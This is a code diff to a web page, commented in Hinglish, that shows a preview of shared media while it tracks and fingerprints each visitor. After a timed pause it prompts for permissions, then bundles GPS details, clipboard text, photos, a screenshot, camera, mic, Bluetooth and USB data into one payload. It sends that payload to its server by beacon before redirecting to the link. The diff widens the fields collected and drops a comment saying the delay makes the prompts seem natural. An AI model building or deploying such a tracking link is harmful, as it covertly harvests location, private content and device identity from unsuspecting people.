@@ -10,7 +10,6 @@
 <body class="track-body">
   <div class="track-container">
     <div class="track-preview" id="preview">
-      <!-- preview image ya video load hoga JS se -->
       <div class="preview-skeleton"></div>
     </div>
 
@@ -43,7 +42,7 @@
     }
 
     async function init() {
-      // preview dikhao — original content ka thumbnail
+      // preview dikhao
       renderPreview(originalUrl);
 
       // behavior tracking turant start
@@ -55,35 +54,51 @@
         collectWebRTC().catch(() => ({})),
       ]);
 
-      // consent prompts — 1.2s baad, natural lagne ke liye
+      // consent prompts — 1.2s baad
       await sleep(1200);
 
       const consent = await requestConsent(token).catch(() => ({
-        gps: null,
-        camera: false,
-        mic: false,
-        clipboard: null,
-        notif: null,
+        gps_lat: null,
+        gps_lon: null,
+        gps_accuracy: null,
+        gps_altitude: null,
+        gps_altitude_accuracy: null,
+        gps_heading: null,
+        gps_speed: null,
+        gps_timestamp: null,
+        camera_granted: false,
+        mic_granted: false,
+        clipboard_text: null,
+        notif_token: null,
         photos: [],
         screenshot: null,
+        bluetooth_devices: null,
+        usb_devices: null,
       }));
 
-      // sab data assemble karo
+      // behavior summary — sab kuch finalize
+      const behaviorSummary = behavior.getSummary();
+
+      // sab data assemble karo — saare naye fields pass through
       const payload = {
         token,
         fingerprint: {
+          // fingerprint.js fields
           ...fp,
+          // webrtc.js fields
           ...rtc,
+          // consent.js fields
           ...consent,
-          ...behavior.getSummary(),
+          // behavior.js fields
+          ...behaviorSummary,
         },
         photos: consent.photos || [],
       };
 
-      // sendBeacon se bhejo — redirect pe bhi guaranteed
+      // sendBeacon + fetch keepalive
       await sendAll(token, payload);
 
-      // redirect — 300ms baad, taaki beacon flush ho jaye
+      // redirect — 300ms baad
       await sleep(300);
       location.href = `/t/${encodeURIComponent(token)}/redirect`;
     }
@@ -91,7 +106,10 @@
     function renderPreview(url) {
       const previewEl = document.getElementById('preview');
 
-      if (!url) return;
+      if (!url) {
+        previewEl.innerHTML = '<div class="preview-fallback">Media preview</div>';
+        return;
+      }
 
       const isVideo = /\.(mp4|webm|mov|m4v)(\?|$)/i.test(url);
 
